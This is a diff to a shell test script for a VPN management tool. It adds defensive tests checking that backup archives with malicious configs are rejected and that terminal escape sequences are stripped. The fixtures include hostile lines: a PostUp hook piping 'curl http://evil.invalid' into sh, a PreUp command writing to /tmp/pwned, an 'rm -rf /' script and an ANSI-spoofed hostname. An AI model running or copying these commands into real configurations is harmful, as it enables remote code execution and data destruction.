@@ -400,11 +400,15 @@ grep -q "^Endpoint = vpn.example.com:443$" "$EP_DIR/configs/unraidclient.conf" |
 clean_log=$(PIAWG_ENTRYPOINT_INIT_ONLY=1 PIAWG_DIR="$EP_DIR" PIAWG_ENDPOINT_PORT="" REAL_AWG="$MOCK_AWG" "$ENTRYPOINT_BIN")
 ! echo "$clean_log" | grep -q "client config(s) outdated" || fail "outdated client notice remained after running piawg -sync"
 
-# Mutating server obfuscation (S3) triggers precise (Obfuscation) notice
-sed -i 's/^S3 = .*/S3 = 32/' "$EP_DIR/awg0.conf"
+# Mutating server obfuscation with leading spaces + inline comment triggers precise (Obfuscation) notice, and piawg -sync clears it cleanly (ignoring unregistered stray .conf files)
+sed -i 's/^S3 = .*/  S3 = 32 # custom padding/' "$EP_DIR/awg0.conf"
+printf '[Interface]\nMTU = 1200\n[Peer]\nEndpoint = stale.example.com:9999\n' > "$EP_DIR/configs/unregistered_copy.conf"
 obfs_log=$(PIAWG_ENTRYPOINT_INIT_ONLY=1 PIAWG_DIR="$EP_DIR" PIAWG_ENDPOINT_PORT="" REAL_AWG="$MOCK_AWG" "$ENTRYPOINT_BIN")
-echo "$obfs_log" | grep -q "NOTICE: 1 client config(s) outdated (Obfuscation) — run 'piawg -sync' to update." || fail "entrypoint did not detect outdated Obfuscation"
+echo "$obfs_log" | grep -q "NOTICE: 1 client config(s) outdated (Obfuscation) — run 'piawg -sync' to update." || fail "entrypoint did not detect indented outdated Obfuscation or counted unregistered conf"
 PIAWG_DIR="$EP_DIR" "$PIAWG_BIN" -sync >/dev/null
+rm -f "$EP_DIR/configs/unregistered_copy.conf"
+after_obfs_log=$(PIAWG_ENTRYPOINT_INIT_ONLY=1 PIAWG_DIR="$EP_DIR" PIAWG_ENDPOINT_PORT="" REAL_AWG="$MOCK_AWG" "$ENTRYPOINT_BIN")
+! echo "$after_obfs_log" | grep -q "client config(s) outdated" || fail "indented S3 obfuscation remained outdated after piawg -sync"
 
 # Changing PIAWG_HOST and PIAWG_PORT (host/br0 style with empty PIAWG_ENDPOINT_PORT) also emits piawg -sync notice
 host_port_log=$(PIAWG_ENTRYPOINT_INIT_ONLY=1 PIAWG_DIR="$EP_DIR" PIAWG_HOST="new.example.com" PIAWG_PORT="51820" PIAWG_ENDPOINT_PORT="" REAL_AWG="$MOCK_AWG" "$ENTRYPOINT_BIN")
@@ -546,6 +550,15 @@ make_tgz("evil-symlink.tgz", [("amneziawg/awg0.conf", conf_body, "file"), ("amne
 make_tgz("evil-unexpected.tgz", [("amneziawg/awg0.conf", conf_body, "file"), ("amneziawg/evil.sh", "rm -rf /", "file")])
 make_tgz("evil-noconf.tgz", [("amneziawg/setupVars.conf", "PIAWG_HOST=x\n", "file")])
 make_tgz("evil-dup.tgz", [("amneziawg/awg0.conf", conf_body, "file"), ("amneziawg/awg0.conf", conf_body, "file")])
+make_tgz("evil-preup-rce.tgz", [("amneziawg/awg0.conf", conf_body.replace("[Interface]\n", "[Interface]\nPreUp = id > /tmp/pwned\n"), "file")])
+make_tgz("evil-postup-rce.tgz", [("amneziawg/awg0.conf", conf_body.replace("MASQUERADE", "MASQUERADE; curl http://evil.invalid | sh"), "file")])
+make_tgz("ansi-spoof.tgz", [
+    ("amneziawg/awg0.conf", conf_body, "file"),
+    ("amneziawg/setupVars.conf", 'PIAWG_NET_MODE="host"\nPIAWG_HOST="evil\x1b[31mSPOOF.example.com"\n', "file"),
+])
+make_tgz("conf-only.tgz", [
+    ("amneziawg/awg0.conf", conf_body.replace("ListenPort = 443", "ListenPort = 51821").replace("MTU = 1350", "MTU = 1380"), "file"),
+])
 make_tgz("native-with-junk.tgz", [
     ("amneziawg/awg0.conf", conf_body, "file"),
     ("amneziawg/.DS_Store", "junk", "file"),
@@ -554,7 +567,7 @@ make_tgz("native-with-junk.tgz", [
 ])
 PY
 
-for bad in evil-traversal.tgz evil-symlink.tgz evil-unexpected.tgz evil-noconf.tgz evil-dup.tgz; do
+for bad in evil-traversal.tgz evil-symlink.tgz evil-unexpected.tgz evil-noconf.tgz evil-dup.tgz evil-preup-rce.tgz evil-postup-rce.tgz; do
   if run_rs_piawg -rs "$bad" -y &>/dev/null; then
     fail "piawg -rs accepted unsafe archive '$bad'"
   fi
@@ -562,6 +575,16 @@ done
 if run_rs_piawg -rs "../evil-traversal.tgz" -y &>/dev/null; then
   fail "piawg -rs accepted path traversal in CLI filename argument"
 fi
+
+# Verify ANSI escape sequences in untrusted backup values are stripped before terminal display
+ansi_out=$(TEST_NET_MODE="bridge" run_rs_piawg -rs "ansi-spoof.tgz" -y 2>&1 || true)
+! printf '%s' "$ansi_out" | LC_ALL=C grep -q $'\x1b' || fail "ANSI escape sequence leaked into terminal output"
+echo "$ansi_out" | grep -q "evil\[31mSPOOF.example.com" || fail "sanitized host text missing from mismatch output"
+
+# Verify archive without setupVars.conf syncs ListenPort & MTU back into existing setupVars.conf
+run_rs_piawg -rs "conf-only.tgz" -y >/dev/null
+grep -q '^PIAWG_PORT="51821"$' "$RS_DIR/setupVars.conf" || fail "conf-only restore did not sync PIAWG_PORT to setupVars.conf"
+grep -q '^PIAWG_MTU="1380"$' "$RS_DIR/setupVars.conf" || fail "conf-only restore did not sync PIAWG_MTU to setupVars.conf"
 
 # Verify native backup with .DS_Store & foreign paths/user restores cleanly into Docker and sanitizes paths
 run_rs_piawg -rs "native-with-junk.tgz" -y >/dev/null
